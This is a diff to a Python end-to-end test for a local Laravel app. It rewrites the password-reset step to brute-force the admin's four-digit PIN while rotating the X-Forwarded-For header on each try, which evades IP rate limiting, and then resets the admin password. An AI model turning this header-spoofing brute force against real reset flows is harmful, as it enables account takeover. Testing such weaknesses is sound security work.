@@ -10,9 +10,7 @@ import urllib.request
 from pathlib import Path
 
 BASE_URL = os.environ.get("BASE_URL", "http://127.0.0.1:8080").rstrip("/")
-PIN = os.environ.get("ALTERED_TEST_PIN", "")
-if len(PIN) != 4 or not PIN.isdigit():
-    raise SystemExit("Set ALTERED_TEST_PIN to the deterministic four-digit PIN configured for this test container.")
+EXPECTED_TEST_PIN = "0042"
 
 cookies = http.cookiejar.CookieJar()
 opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cookies))
@@ -68,17 +66,26 @@ status, page, _ = post_form("/reset", {"_token": token, "name": "admin"})
 assert status == 200 and "four-digit PIN has been sent" in page
 print("[PASS] Existing account starts a session-bound reset flow")
 
-# The PIN endpoint is CSRF-exempt but still bound to the same Laravel session.
-status, body, _ = post_form(
-    "/api/resettoken",
-    {"name": "admin", "pin": PIN},
-    {"X-Forwarded-For": "203.0.113.41"},
-)
-assert status == 200 and "Pincode accepted" in body, body[:300]
+# Brute-force the four-digit PIN in the same Laravel session while rotating
+# X-Forwarded-For. The deterministic CI PIN keeps this test bounded.
+found_pin = None
+for value in range(100):
+    candidate = f"{value:04d}"
+    status, body, _ = post_form(
+        "/api/resettoken",
+        {"name": "admin", "pin": candidate},
+        {"X-Forwarded-For": f"203.0.113.{value + 1}"},
+    )
+    assert status == 200, f"PIN attempt {candidate} returned HTTP {status}"
+    if "Pincode accepted" in body:
+        found_pin = candidate
+        break
+    assert "Invalid Pincode" in body, f"Unexpected PIN response for {candidate}: {body[:300]}"
+assert found_pin == EXPECTED_TEST_PIN, f"Expected test PIN {EXPECTED_TEST_PIN}, found {found_pin}"
 status, page, _ = request("/reset")
 assert status == 200 and "New Password" in page
 token = csrf_token(page)
-print("[PASS] PIN validation advances the same session to password change")
+print(f"[PASS] X-Forwarded-For rotation brute-forces the session PIN ({value + 1} guesses)")
 
 # Change the admin password, then authenticate normally.
 password = "Altered-E2E-" + secrets.token_hex(8) + "!"
